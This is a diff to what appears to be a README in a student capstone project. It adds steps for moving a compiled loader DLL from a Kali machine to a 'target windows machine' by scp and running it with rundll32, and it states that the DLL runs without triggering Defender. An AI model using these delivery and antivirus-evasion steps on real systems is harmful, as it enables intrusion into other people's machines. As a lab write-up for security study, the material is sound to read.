@@ -37,7 +37,20 @@ x86_64-w64-mingw32-g++ -shared --static new.loader.cpp -o new.loader.dll -fpermi
 
 ![image](https://github.com/Duncanqwe/Capstone/assets/70866959/6a18bd71-a895-4608-a2b2-8a3bd6a1223c)
 
-### Move the 
+### Move the dll file
+
+Once compiled, move to the windows machine and move to where you want to file stored
+
+After that move the dll file to the target windows machine
+```
+scp kali@`Kali IP`:~/Downloads/scripts/new.loader.dll .
+```
+
+then to execute the file run
+```
+rundll32.exe <filename.dll>, DllRegisterServer
+```
+
 
 
 dll runs without setting off defender
